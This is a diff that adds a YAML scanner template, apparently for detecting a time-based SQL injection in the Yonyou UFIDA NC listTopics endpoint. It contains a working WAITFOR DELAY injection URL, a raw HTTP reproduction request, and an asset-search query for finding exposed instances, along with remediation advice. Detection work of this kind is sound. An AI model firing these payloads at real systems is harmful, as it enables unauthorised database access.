@@ -1,0 +1,92 @@
+Id:
+VulnIde: 'vuln-Tss-0370-2'
+Name: '用友UFIDA NC listTopics存在SQL注入漏洞'
+CVEId: ''
+PrivilegeVuln: 0
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: GET
+    Url: '/portal/fm/forum/main_action?cmd=listTopics&dirId=11'';1--+'
+    Headers: |-
+      Cookie: JSESSIONID=8EBDF4C237BC5C74D3DCFBC03A800E45.server1; sl-session=jDXMDyG3JGVNQdvtd8uUlQ==; JSESSIONID=5BD4AC755F0F34EF57DA011EAD45C94C.server1
+    Remark: '第一步（基线）：把延时/重负载表达式换成常量 1 的同一请求，实测正常耗时'
+  - Method: GET
+    Url: '/portal/fm/forum/main_action?cmd=listTopics&dirId=11'';WAITFOR+DELAY''0:0:5''--+'
+    Headers: |-
+      Cookie: JSESSIONID=8EBDF4C237BC5C74D3DCFBC03A800E45.server1; sl-session=jDXMDyG3JGVNQdvtd8uUlQ==; JSESSIONID=5BD4AC755F0F34EF57DA011EAD45C94C.server1
+    Remark: '第二步（注入）：原始载荷（含延时/重负载表达式），耗时显著长于基线即判定'
+MatchRules:
+  - MatchType: time
+    ResponseIndex: 1
+    Target: body
+    Condition: gt_baseline
+    Content: ''
+    BaselineIndex: 0
+    DeltaMs: 4000
+TestDepth: single-domain
+Verification: unverified
+Confidence: 55
+Author: TestSecScan
+CweId: 'CWE-89'
+CvssScore: '8.1'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】一、漏洞简介
+
+  用友UFIDA NC listTopics存在SQL注入漏洞，攻击者可通过该漏洞获取数据库敏感信息。
+
+  二、影响版本
+
+  用友UFIDA NC
+
+  三、资产测绘
+
+  hunter
+
+  app.name="用友 UFIDA NC"
+
+  特征
+
+
+
+
+
+  四、漏洞复现
+
+
+  GET /portal/fm/forum/main_action?cmd=listTopics&dirId=11';WAITFOR+DELAY'0:0:5'--+ HTTP/1.1
+  Host: xx.xx.xx.xx
+  Cache-Control: max-age=0
+  Upgrade-Insecure-Requests: 1
+  User-Agent: Mozilla/5.0 (Macintosh; Intel Mac OS X 10_15_7) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/116.0.0.0 Safari/537.36
+  Accept: text/html,application/xhtml+xml,application/xml;q=0.9,image/avif,image/webp,image/apng,*/*;q=0.8,application/signed-exchange;v=b3;q=0.7
+  Accept-Encoding: gzip, deflate
+  Accept-Language: zh-CN,zh;q=0.9,en;q=0.8
+  Cookie: JSESSIONID=8EBDF4C237BC5C74D3DCFBC03A800E45.server1; sl-session=jDXMDyG3JGVNQdvtd8uUlQ==; JSESSIONID=5BD4AC755F0F34EF57DA011EAD45C94C.server1
+  Connection: close
+
+
+
+
+
+  sqlmap
+
+
+  GET /portal/fm/forum/main_action?cmd=listTopics&dirId=11 HTTP/1.1
+  Host: xx.xx.xx.xx
+  Cache-Control: max-age=0
+  Upgrade-Insecure-Requests: 1
+  User-Agent: Mozilla/5.0 (Macintosh; Intel Mac OS X 10_15_7) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/116.0.0.0 Safari/537.36
+  Accept: text/html,application/xhtml+xml,application/xml;q=0.9,image/avif,image/webp,image/apng,*/*
+  【判定依据（耗时基线）】载荷里是**重负载**表达式（`WAITFOR+DELAY'0:0:5'` 这类需要大量计算/延时的构造），注入请求耗时 ≥ 基线请求（同请求、把重负载表达式换成常量 `1`）耗时 + 4000ms 即判定。用同一次扫描的实测基线，避免绝对阈值在慢网络误报。
+  【已知边界】目标侧缓存/限流/抖动会干扰；数据库对重负载函数的支持因方言而异。
+  【语料来源】xsssql（xsssql/aid-5166）
+Solution: |-
+  使用参数化查询/预编译语句；对输入做类型与白名单校验；数据库账户最小权限；对接口做频率限制与超时控制（降低重负载注入的影响）。
+AddTime: 2026-09-20T00:00:00+08:00
+References: 'https://github.com/dontian122/POC'
+PocType: yaml
+PocNum: 2
+Hash: ""
